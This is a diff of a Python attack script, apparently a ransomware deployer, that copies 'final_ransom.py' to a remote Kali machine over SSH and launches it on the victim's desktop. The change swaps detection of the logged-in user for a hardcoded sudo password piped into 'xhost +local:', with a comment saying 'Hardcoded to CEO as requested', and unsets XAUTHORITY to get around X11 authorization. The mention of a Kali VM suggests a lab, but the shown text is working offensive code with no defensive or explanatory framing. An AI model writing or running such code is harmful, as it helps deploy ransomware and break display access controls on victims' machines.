@@ -158,24 +158,18 @@ root.mainloop()
         ssh.exec_command("chmod +x /tmp/final_ransom.py")
         sftp.close()
 
-        print("[*] Detecting active physical user on Kali VM...")
+        print("[*] Bypassing X11 authorization via xhost...")
         
-        # THE DYNAMIC CHECK: Ask the OS who is logged into :0
-        stdin, stdout, stderr = ssh.exec_command("who | grep '(:0)' | awk '{print $1}' | head -n 1")
-        active_user = stdout.read().decode().strip()
+        # Hardcoded to CEO as requested
+        cmd = f"echo '{PASSWORD}' | sudo -S env DISPLAY=:0 xhost +local:{USERNAME}"
+        stdin, stdout, stderr = ssh.exec_command(cmd)
+        stdout.channel.recv_exit_status() 
         
-        if not active_user:
-            print("[-] Could not detect an active user on the physical display (:0).")
-            print("    Make sure a user is logged into the Kali GUI.")
-            ssh.close()
-            sys.exit(1)
-            
-        print(f"[+] Detected active user: {active_user}")
-        print(f"[*] Targeting Xauthority file: /home/{active_user}/.Xauthority")
+        time.sleep(1) 
 
         exec_cmd = (
             f"export DISPLAY=:0; "
-            f"export XAUTHORITY=/home/{active_user}/.Xauthority; "
+            f"unset XAUTHORITY; "
             f"nohup python3 /tmp/final_ransom.py > /tmp/gui_out.log 2>&1 &"
         )
         
